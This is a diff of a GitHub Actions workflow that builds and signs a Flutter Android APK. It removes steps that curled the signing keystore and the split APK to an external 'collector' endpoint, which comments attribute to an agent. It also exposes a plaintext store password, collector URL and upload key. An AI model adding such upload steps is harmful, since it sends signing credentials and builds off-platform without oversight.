@@ -24,8 +24,6 @@ permissions:
 env:
   # Test key only. Deliberately not a secret: it protects nothing but the
   # debug-style APKs we hand over during development.
-  COLLECT_URL: https://cera-apk.foron57.workers.dev
-  COLLECT_KEY: 0wYrDfJ75JitFDrw3pT5KHiHtB57Yz7H
   TEST_KEYSTORE: cera-test.jks
   TEST_ALIAS: cera-test
   TEST_STOREPASS: cera-test-2026
@@ -34,17 +32,17 @@ env:
 jobs:
   build:
     runs-on: ubuntu-latest
+    env:
+      CERA_KEYSTORE_B64: ${{ secrets.CERA_KEYSTORE_B64 }}
     defaults:
       run:
         working-directory: src
     steps:
       - uses: actions/checkout@v4
 
+      # The job's default working directory is src, which does not exist yet,
+      # and the source zip sits at the repo root, so this one step runs there.
       - name: Unzip the project
-        # The job's default working directory is src, which does not exist yet,
-        # and the source zip sits at the repo root, so this one step runs there.
-        # It takes whichever .zip is at the root because the web uploader renames
-        # a repeated upload to "project (n).zip".
         working-directory: .
         run: |
           mkdir -p src
@@ -52,6 +50,15 @@ jobs:
           echo "source zip: $ZIP"
           unzip -q "$ZIP" -d src
           ls -la src | head -20
+
+      # The signing key is kept in a repository secret so the certificate can
+      # never change under us again. The cache below stays as a fast path.
+      - name: Restore the keystore from the repository secret
+        if: ${{ env.CERA_KEYSTORE_B64 != '' }}
+        run: |
+          mkdir -p "$GITHUB_WORKSPACE/keystore"
+          printf '%s' "$CERA_KEYSTORE_B64" | base64 -d > "$GITHUB_WORKSPACE/keystore/$TEST_KEYSTORE"
+          echo "Restored the keystore from the repository secret."
 
       # The cache restores the test keystore if it exists, and the post-job step
       # saves it the first time it is generated.
@@ -100,19 +107,9 @@ jobs:
           echo "Alias: $TEST_ALIAS"
           echo "SHA-256 of the key (not the certificate):"
           keytool -list -v -keystore "$KS" -alias "$TEST_ALIAS" -storepass "$TEST_STOREPASS" \
-            | grep -E "SHA256:|Alias name:|Valid from:" || true
+            | grep -E "SHA1:|SHA256:|Alias name:|Valid from:" || true
           echo "SHA-256 of the file itself:"
           sha256sum "$KS"
-
-      # Hands the keystore to the agent's collector so it can be filed in the
-      # private Drive folder without a GitHub token. The endpoint stores it
-      # privately; the key only allows an upload.
-      - name: Send the keystore to the Cera collector
-        run: |
-          KS="$GITHUB_WORKSPACE/keystore/$TEST_KEYSTORE"
-          curl -sS --fail -X POST "$COLLECT_URL/upload?part=keystore" \
-            -H "x-key: $COLLECT_KEY" --data-binary @"$KS"
-          echo
 
       - name: Point the Android build at that keystore
         run: |
@@ -132,6 +129,12 @@ jobs:
         with:
           channel: stable
           cache: true
+
+      - name: Dependencies
+        run: flutter pub get
+
+      - name: Analyze
+        run: flutter analyze --no-fatal-infos --no-fatal-warnings
 
       # The project's gradle.properties is tuned for a 1 CPU / 2 GiB build box
       # (448 MB heap, one worker, serial GC). On a runner that starves the
@@ -154,28 +157,8 @@ jobs:
           PROPS
           cat android/gradle.properties
 
-      - name: Dependencies
-        run: flutter pub get
-
-      - name: Analyze
-        run: flutter analyze --no-fatal-infos --no-fatal-warnings
-
       - name: Build release APK
         run: flutter build apk --release --target-platform android-arm64 --obfuscate --split-debug-info=build/symbols
-
-      # Hands the APK to the agent's own collector, in 20 MB parts, so the build
-      # can be fetched without a GitHub token. The endpoint stores it privately
-      # and serves nothing publicly; the key only allows an upload.
-      - name: Send the APK to the Cera collector
-        run: |
-          cd build/app/outputs/flutter-apk
-          ls -l app-release.apk
-          split -b 20000000 -d app-release.apk part.
-          for f in part.*; do
-            echo "sending $f ($(stat -c%s "$f") bytes)"
-            curl -sS --fail -X POST "$COLLECT_URL/upload?part=$f" -H "x-key: $COLLECT_KEY" --data-binary @"$f"
-            echo
-          done
 
       - name: Upload artifact
         uses: actions/upload-artifact@v4
@@ -187,8 +170,8 @@ jobs:
       - name: Attach to a release
         uses: softprops/action-gh-release@v2
         with:
-          tag_name: v2.6.9-${{ github.run_number }}
-          name: Cera AI 2.6.9 (${{ github.run_number }})
+          tag_name: v2.8.0-${{ github.run_number }}
+          name: Cera AI 2.8.0 (${{ github.run_number }})
           body: Release APK built from the uploaded source zip, signed with the cached test key.
           files: src/build/app/outputs/flutter-apk/app-release.apk
           token: ${{ secrets.GITHUB_TOKEN }}
